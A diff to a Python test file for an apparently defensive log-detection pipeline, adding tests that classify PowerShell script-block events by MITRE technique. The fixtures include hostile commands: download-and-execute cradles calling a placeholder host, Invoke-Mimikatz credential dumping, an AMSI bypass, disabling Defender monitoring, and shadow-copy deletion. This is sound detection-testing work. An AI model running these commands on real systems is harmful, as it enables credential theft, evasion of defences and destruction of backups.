@@ -1,6 +1,7 @@
 """Windows, Linux and logon-graph detection added for M05-02, M05-03 and M06-02."""
 import json
 import random
+import time
 import unittest
 
 from blue import simulate as s
@@ -131,6 +132,42 @@ class Windows(unittest.TestCase):
             with self.assertRaises(ParseError):
                 make(i, provider)
 
+    def script(self, text, at=5, host="APP01"):
+        return "windows", json.dumps({"TimeCreated": f"2026-12-01T00:00:{at:02}+00:00", "EventID": 4104, "Computer": host, "Provider": "Microsoft-Windows-PowerShell", "EventData": {"ScriptBlockText": text, "Path": ""}})
+
+    def test_scripts(self):
+        for text, want in {
+            "$c = New-Object Net.WebClient\nIEX $c.DownloadString('http://x/a')": "T1059.001", "iwr http://x/a | iex": "T1059.001", "I`E`X (New-Object Net.WebClient).('Down'+'loadString')('http://x')": "T1059.001",
+            "[Reflection.Assembly]::Load([Convert]::FromBase64String($a))": "T1059.001", "Invoke-Mimikatz -DumpCreds": "T1003.001", "[Ref].Assembly.GetType('System.Management.Automation.Am'+'siUtils')": "T1562.001",
+            "Set-MpPreference -DisableRealtimeMonitoring $true": "T1562.001", "Get-WmiObject Win32_ShadowCopy | ForEach-Object { $_.Delete() }": "T1490",
+            "New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $s": "T1558.003", "Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList calc": "T1047",
+            "vssadmin delete shadows /all": "T1490",
+            "Invoke-WebRequest https://x/setup.msi -OutFile setup.msi": None, "Get-WmiObject Win32_Process": None, "Get-WmiObject Win32_ShadowCopy | Format-Table": None, "Set-MpPreference -DisableRealtimeMonitoring $false": None,
+            "$index = 1; Invoke-RestMethod https://x/api": None, "Get-Service | Where-Object Status -eq Running": None, "": None}.items():
+            e = normalize(*self.script(text))
+            self.assertEqual((e.kind, e.host_id, e.mitre_hint), ("script", "app01", want), text)
+
+    def test_script_reaches_the_analyst(self):
+        p = pipeline()
+        p.ingest([self.script("# harmless line\n" * 1500 + "Invoke-Mimikatz -DumpCreds", host="DC01")])
+        i, = p.incidents.values()
+        self.assertEqual((i["label"], i["techniques"]), ("uncertain", ["T1003.001"]))
+        self.assertIn("Invoke-Mimikatz", i["explanation"]["evidence"][0]["raw_log"])       # not only the harmless start
+        self.assertIn(("isolate_host", "dc01"), {(a.intent, a.target) for a in i["actions"]})
+        self.assertFalse(p.soar.enforced)
+
+    def test_harmless_scripts_are_quiet_and_kept_short(self):
+        p = pipeline()
+        p.ingest([self.script("Get-Service\n" * 2000, at) for at in range(40)])
+        self.assertFalse(p.incidents)
+        self.assertLessEqual(max(len(e.raw_log) for e in p.events), 2000)
+
+    def test_hostile_scripts_do_not_stall_the_parser(self):
+        for text in ("powershell -e ", "iex ", "' + ", "lsass ", "wmic ", "set-mppreference ", "net user ", "a\n", "' ", "net.sockets.tcpclient "):
+            began = time.perf_counter()
+            normalize(*self.script(text * (60000 // len(text))))
+            self.assertLess(time.perf_counter() - began, 2, text)
+
     def test_xml_provider(self):
         xml = ("<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>1</EventID>"
                "<TimeCreated SystemTime='2026-12-01T00:00:10.1234567Z'/><Computer>APP01.lab.local</Computer></System><EventData><Data Name='CommandLine'>vssadmin delete shadows</Data>"
@@ -187,9 +224,9 @@ class Graph(unittest.TestCase):
 
 class Knowledge(unittest.TestCase):
     def test_every_technique_has_advice(self):
-        from blue.normalize import COMMANDS, PERSISTENCE, PRIVILEGE, ROOT_TRICKS
+        from blue.normalize import COMMANDS, PERSISTENCE, PRIVILEGE, ROOT_TRICKS, SCRIPTS
         from blue.triage import KB
-        used = {t for t, _ in COMMANDS} | {t for t, _ in PERSISTENCE.values()} | set(PRIVILEGE.values()) | {t for t, _ in ROOT_TRICKS} | {"T1059.004", "T1021", "T1021.004"}
+        used = {t for t, _ in COMMANDS + SCRIPTS} | {t for t, _ in PERSISTENCE.values()} | set(PRIVILEGE.values()) | {t for t, _ in ROOT_TRICKS} | {"T1059.004", "T1021", "T1021.004"}
         self.assertLessEqual(used, {k["id"] for k in KB})
 
 
